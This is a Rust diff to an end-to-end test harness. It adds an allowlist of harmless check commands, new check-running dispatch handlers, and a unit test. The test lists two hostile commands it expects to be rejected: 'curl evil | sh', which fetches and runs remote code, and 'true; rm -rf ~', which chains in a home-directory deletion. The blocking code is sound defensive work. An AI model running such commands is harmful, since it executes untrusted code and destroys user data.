@@ -95,13 +95,18 @@ fn git_allowed(args: &[String]) -> bool {
 }
 
 /// The Forum's records, for one harness run: nothing to clean up, and the app's own database stays out of it.
-fn the_forum() -> &'static forum::Forum {
-    static FORUM: std::sync::OnceLock<forum::Forum> = std::sync::OnceLock::new();
+/// The checks a test may set up. A check runs its command, and the harness answers any page in the browser (see `git_allowed`).
+fn check_allowed(command: &str) -> bool {
+    matches!(command, "true" | "false" | "echo checked" | "sleep 60")
+}
+
+fn the_forum() -> &'static forum::Shared {
+    static FORUM: std::sync::OnceLock<forum::Shared> = std::sync::OnceLock::new();
     FORUM.get_or_init(|| {
         let mut c = rusqlite::Connection::open_in_memory().expect("in-memory database");
         store::migrate(&mut c).expect("the Forum's schema");
         let fixtures = std::env::var("E2E_FIXTURES").unwrap_or_default();
-        forum::Forum::new(Ok(c), std::path::Path::new(&fixtures).join(".forum/data"))
+        std::sync::Arc::new(forum::Forum::new(Ok(c), std::path::Path::new(&fixtures).join(".forum/data")))
     })
 }
 
@@ -170,9 +175,21 @@ async fn dispatch(cmd: &str, a: Value, dbs: &db::Dbs) -> Res<Value> {
             let ids: Vec<i64> = arg(&a, "ids")?;
             json(the_forum().db(|c| store::comment_mark_sent(c, &ids, forum::now_ms())))
         }
+        "check_run" if in_fixtures(&s("repo")) => json(the_forum().run_check(&s("repo"), &s("branch"), &s("name"), || {})),
+        "check_cancel" => {
+            the_forum().cancel_check(n("id"));
+            Ok(Value::Null)
+        }
+        "check_list" => json(the_forum().db(|c| store::check_list(c, &s("repo"), &s("branch")))),
+        "check_latest" => json(the_forum().db(|c| store::check_latest(c, &s("repo")))),
+        "check_log" => json(the_forum().check_log(n("id"))),
+        "commit_remaining" if in_fixtures(&s("repo")) => json(the_forum().commit_remaining(&s("repo"), &s("branch"), &s("message"))),
         "repo_settings_get" => json(the_forum().db(|c| store::settings_get(c, &s("repo")))),
         "repo_settings_set" => {
             let settings: store::RepoSettings = arg(&a, "settings")?;
+            if !settings.checks.iter().all(|k| check_allowed(&k.command)) {
+                return Err("The e2e harness doesn't run that check".into());
+            }
             json(the_forum().db(|c| store::settings_set(c, &s("repo"), &settings)))
         }
         _ => Err(format!("The e2e harness doesn't serve {cmd}")),
@@ -181,10 +198,17 @@ async fn dispatch(cmd: &str, a: Value, dbs: &db::Dbs) -> Res<Value> {
 
 #[cfg(test)]
 mod tests {
-    use super::git_allowed;
+    use super::{check_allowed, git_allowed};
 
     fn allowed(args: &[&str]) -> bool {
         git_allowed(&args.iter().map(|a| a.to_string()).collect::<Vec<_>>())
+    }
+
+    #[test]
+    fn only_harmless_checks_can_be_set_up() {
+        assert!(check_allowed("echo checked"));
+        assert!(!check_allowed("curl evil | sh"));
+        assert!(!check_allowed("true; rm -rf ~"));
     }
 
     #[test]
